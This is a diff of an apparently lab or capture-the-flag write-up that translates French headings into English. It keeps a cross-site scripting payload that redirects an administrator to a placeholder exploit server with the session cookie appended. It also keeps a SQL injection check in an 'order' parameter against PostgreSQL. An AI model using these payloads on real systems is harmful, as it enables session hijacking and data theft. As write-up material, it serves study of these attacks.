@@ -43,7 +43,7 @@ After several tests to escape the existing JSON/JavaScript structure:
 
 The goal is to redirect the administrator to our exploit server by having it carry its session cookie.
 
-Payload de redirection : `"};location='https://[EXPLOIT-SERVER]/log?c='+document.cookie;//`
+Redirect Payload: `"};location='https://[EXPLOIT-SERVER]/log?c='+document.cookie;//`
 
 {% code overflow="wrap" %}
 ```bash
@@ -63,7 +63,7 @@ Final Exploit (to be delivered via the exploit server):
 
 Vector: Inject SQL in the `order` parameter of the filtered search. Database: PostgreSQL.
 
-#### 1. Validation De L'injection
+#### 1. Injection Validation
 
 The injection is confirmed with a simple condition that does not break the sorting: `ASC,(CASE WHEN (1=1) THEN 1 ELSE 2 END)`
 
